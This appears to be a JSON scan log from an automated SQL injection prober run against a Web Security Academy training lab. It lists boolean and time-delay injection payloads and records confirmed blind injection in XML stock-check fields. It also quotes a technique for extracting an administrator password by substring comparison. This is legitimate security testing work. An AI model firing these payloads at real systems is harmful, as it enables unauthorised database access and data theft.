@@ -1,0 +1,1125 @@
+{
+ "key": "sqli-xml-filter-bypass",
+ "family": "sql_injection",
+ "started_at": "2026-12-14T22:15:49+0700",
+ "instance": "https://0a4f00470471988d811d704400bb00b9.web-security-academy.net",
+ "requests": [
+  {
+   "name": "kiem_ton_kho",
+   "transaction": {
+    "request": {
+     "method": "POST",
+     "url": "https://0a4f00470471988d811d704400bb00b9.web-security-academy.net/product/stock",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Content-Type": "application/xml",
+      "Cookie": "session=[che]",
+      "Content-Length": "107",
+      "Host": "0a4f00470471988d811d704400bb00b9.web-security-academy.net"
+     },
+     "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>"
+    },
+    "response": {
+     "status_code": 200,
+     "length": 9,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "xml:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "xml:storeId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "xml:productId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8350,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "SQL Injection (boolean-based differential)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.85,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #6 (TRUE condition (numeric)) on productId (xml): POST /product/stock → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #7 (FALSE condition (numeric)) on productId (xml): POST /product/stock → HTTP 400; baseline HTTP 200."
+         },
+         {
+          "location": "xml.productId",
+          "description": "Condition appended to the value: 1 AND 1=1 (true) / 1 AND 1=2 (false)"
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #4 and #5): the TRUE condition did not return the baseline page (HTTP 200, similarity 0.50)."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #6 (TRUE condition) returned the baseline page (HTTP 200, similarity 1.00); probe #7 (FALSE condition) returned a different page (HTTP 400, similarity 0.00). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A TRUE condition appended to productId (xml) returned the baseline page and the matching FALSE condition returned a different one, so the injected condition is evaluated by the database. No error message was needed to see this.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 7,
+       "inputs": [
+        {
+         "input_id": "xml:productId:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (numeric context)"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1024,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 403,
+         "length": 17,
+         "response_time_ms": 2000,
+         "observation": "HTTP 403 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1093,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 4,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1077,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 5,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1067,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 6,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1033,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "POST /product/stock",
+         "status_code": 400,
+         "length": 26,
+         "response_time_ms": 1032,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": [
+        "HTTP 403 answered the plain payload on xml:productId:1; XML values are sent as XML character references from here on."
+       ]
+      },
+      "knowledge": [
+       {
+        "logic_id": "sql_injection/boolean-blind#trigger-conditions",
+        "category": "Boolean-based blind SQL injection (conditional responses): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 10.4839,
+        "mechanism": "The response must differ between a true and a false condition. The textbook case is a tracking cookie whose value is looked up in a table: the page shows a \"Welcome back\" message only when the lookup returns a row. The difference can be a single line of a long page, a different status code or a redirect. Nothing in one request and response shows it, because each response looks normal on its own. The active probe reports it as SQL Injection (boolean-based differential), and the sequence analysis of two captured requests as Injection confirmed by conditional responses. A value that is only echoed back, or a search that simply finds nothing for both variants, is not this."
+       },
+       {
+        "logic_id": "sql_injection/boolean-blind#mechanism",
+        "category": "Boolean-based blind SQL injection (conditional responses): Mechanism",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 5.723,
+        "mechanism": "In a blind injection the application returns neither the query results nor database errors, but it still behaves differently depending on whether the query returned rows. An injected condition that is true leaves the behaviour unchanged and a false one changes it, so every request answers one yes/no question. Data is read one character at a time by comparing a substring with a guess and halving the range each time. SUBSTRING is called SUBSTR on Oracle. Fix: parameterised queries; the measures are the same as for any other SQL injection."
+       },
+       {
+        "logic_id": "sql_injection/boolean-blind#confirmation",
+        "category": "Boolean-based blind SQL injection (conditional responses): Confirmation",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 5.0783,
+        "mechanism": "Send a pair that differs only in the truth of the condition: xyz' AND '1'='1 and xyz' AND '1'='2 for a string, or 7 AND 1=1 and 7 AND 1=2 for a number. The true variant must return the baseline page and the false variant a different one. When the difference is small, repeat the pair with other constants and require the same two pages again, so per-request noise such as tokens or adverts is ruled out. Avoid OR 1=1: if the value reaches an UPDATE or DELETE it can change every row. Extraction then asks xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 'm and narrows the range."
+       },
+       {
+        "logic_id": "sql_injection/authentication-bypass#trigger-conditions",
+        "category": "SQL injection in a login query (authentication bypass): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection",
+        "score": 3.598,
+        "mechanism": "The request goes to a login or authentication endpoint and its username or password field carries a quote followed by a comment or a boolean condition (payload kinds quote-comment and quote-boolean). The response shows a successful login without the right password: a redirect to an account page, a new session cookie, or a logged-in page. A failed attempt is as telling when the field is injectable: a single quote in the username answers HTTP 500 where a wrong password normally answers \"Invalid username or password\". With an error signature the analyzer reports SQL Injection (error-based indicator); with a bare 500, Possible SQL Injection (server error after SQL payload)."
+       },
+       {
+        "logic_id": "sql_injection/error-message-disclosure#trigger-conditions",
+        "category": "Database error message disclosure without injected input: Trigger conditions",
+        "source_url": "https://cwe.mitre.org/data/definitions/209.html",
+        "score": 2.0788,
+        "mechanism": "The response body contains an engine signature such as SQLSTATE, ORA-00933, \"You have an error in your SQL syntax\", java.sql.SQLException, PDOException or SequelizeDatabaseError, and no input of the request carries SQL syntax: no quote, no boolean condition, no UNION, no comment. The analyzer reports this as Database error message disclosure with CWE-209 and low severity. It deliberately does not say SQL injection, because nothing in the request shows that user input reached the query. The status code is often 500, but an error printed inside a 200 page counts the same."
+       }
+      ],
+      "knowledge_retriever": "bm25"
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "xml:storeId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 9428,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "SQL Injection (boolean-based differential)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.85,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #6 (TRUE condition (numeric)) on storeId (xml): POST /product/stock → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #7 (FALSE condition (numeric)) on storeId (xml): POST /product/stock → HTTP 400; baseline HTTP 200."
+         },
+         {
+          "location": "xml.storeId",
+          "description": "Condition appended to the value: 1 AND 1=1 (true) / 1 AND 1=2 (false)"
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #4 and #5): the TRUE condition did not return the baseline page (HTTP 200, similarity 0.50)."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #6 (TRUE condition) returned the baseline page (HTTP 200, similarity 1.00); probe #7 (FALSE condition) returned a different page (HTTP 400, similarity 0.00). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A TRUE condition appended to storeId (xml) returned the baseline page and the matching FALSE condition returned a different one, so the injected condition is evaluated by the database. No error message was needed to see this.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 7,
+       "inputs": [
+        {
+         "input_id": "xml:storeId:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (numeric context)"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1093,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 403,
+         "length": 17,
+         "response_time_ms": 3004,
+         "observation": "HTTP 403 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1035,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 4,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1118,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 5,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1062,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 6,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 980,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "POST /product/stock",
+         "status_code": 400,
+         "length": 26,
+         "response_time_ms": 1108,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": [
+        "HTTP 403 answered the plain payload on xml:storeId:1; XML values are sent as XML character references from here on."
+       ]
+      },
+      "knowledge": [
+       {
+        "logic_id": "sql_injection/boolean-blind#trigger-conditions",
+        "category": "Boolean-based blind SQL injection (conditional responses): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 10.4839,
+        "mechanism": "The response must differ between a true and a false condition. The textbook case is a tracking cookie whose value is looked up in a table: the page shows a \"Welcome back\" message only when the lookup returns a row. The difference can be a single line of a long page, a different status code or a redirect. Nothing in one request and response shows it, because each response looks normal on its own. The active probe reports it as SQL Injection (boolean-based differential), and the sequence analysis of two captured requests as Injection confirmed by conditional responses. A value that is only echoed back, or a search that simply finds nothing for both variants, is not this."
+       },
+       {
+        "logic_id": "sql_injection/boolean-blind#mechanism",
+        "category": "Boolean-based blind SQL injection (conditional responses): Mechanism",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 5.723,
+        "mechanism": "In a blind injection the application returns neither the query results nor database errors, but it still behaves differently depending on whether the query returned rows. An injected condition that is true leaves the behaviour unchanged and a false one changes it, so every request answers one yes/no question. Data is read one character at a time by comparing a substring with a guess and halving the range each time. SUBSTRING is called SUBSTR on Oracle. Fix: parameterised queries; the measures are the same as for any other SQL injection."
+       },
+       {
+        "logic_id": "sql_injection/boolean-blind#confirmation",
+        "category": "Boolean-based blind SQL injection (conditional responses): Confirmation",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 5.0783,
+        "mechanism": "Send a pair that differs only in the truth of the condition: xyz' AND '1'='1 and xyz' AND '1'='2 for a string, or 7 AND 1=1 and 7 AND 1=2 for a number. The true variant must return the baseline page and the false variant a different one. When the difference is small, repeat the pair with other constants and require the same two pages again, so per-request noise such as tokens or adverts is ruled out. Avoid OR 1=1: if the value reaches an UPDATE or DELETE it can change every row. Extraction then asks xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 'm and narrows the range."
+       },
+       {
+        "logic_id": "sql_injection/authentication-bypass#trigger-conditions",
+        "category": "SQL injection in a login query (authentication bypass): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection",
+        "score": 3.598,
+        "mechanism": "The request goes to a login or authentication endpoint and its username or password field carries a quote followed by a comment or a boolean condition (payload kinds quote-comment and quote-boolean). The response shows a successful login without the right password: a redirect to an account page, a new session cookie, or a logged-in page. A failed attempt is as telling when the field is injectable: a single quote in the username answers HTTP 500 where a wrong password normally answers \"Invalid username or password\". With an error signature the analyzer reports SQL Injection (error-based indicator); with a bare 500, Possible SQL Injection (server error after SQL payload)."
+       },
+       {
+        "logic_id": "sql_injection/error-message-disclosure#trigger-conditions",
+        "category": "Database error message disclosure without injected input: Trigger conditions",
+        "source_url": "https://cwe.mitre.org/data/definitions/209.html",
+        "score": 2.0788,
+        "mechanism": "The response body contains an engine signature such as SQLSTATE, ORA-00933, \"You have an error in your SQL syntax\", java.sql.SQLException, PDOException or SequelizeDatabaseError, and no input of the request carries SQL syntax: no quote, no boolean condition, no UNION, no comment. The analyzer reports this as Database error message disclosure with CWE-209 and low severity. It deliberately does not say SQL injection, because nothing in the request shows that user input reached the query. The status code is often 500, but an error printed inside a 200 page counts the same."
+       }
+      ],
+      "knowledge_retriever": "bm25"
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:session:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8852,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:session:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1093,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "[original value]'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1211,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "[original value]' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1060,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "[original value]' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1069,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "[original value]'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1094,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "[original value]'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1118,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "[original value]'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1077,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "[original value]'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1105,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "header:User-Agent:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 9209,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "header:User-Agent:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1136,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1226,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1121,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1157,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1059,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1150,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1131,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1203,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a4f00470471988d811d704400bb00b9.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a4f00470471988d811d704400bb00b9.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4498,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "query:productId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 6269,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4498,
+         "response_time_ms": 1050,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1060,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1055,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1048,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1022,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1007,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:session:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 9891,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:session:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4498,
+         "response_time_ms": 1046,
